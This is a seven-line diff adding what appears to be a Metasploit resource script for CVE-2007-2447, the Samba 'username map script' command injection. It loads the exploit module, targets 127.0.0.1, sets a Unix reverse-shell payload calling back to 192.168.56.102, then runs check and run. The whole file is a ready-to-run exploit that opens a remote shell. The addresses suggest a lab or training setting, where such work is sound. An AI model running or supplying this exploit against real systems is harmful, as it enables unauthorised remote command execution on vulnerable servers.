@@ -1,0 +1,7 @@
+# CVE-2007-2447 — Samba "username map script" command injection (139/445)
+use exploit/multi/samba/usermap_script
+set RHOSTS 127.0.0.1
+set PAYLOAD cmd/unix/reverse
+set LHOST 192.168.56.102
+check
+run
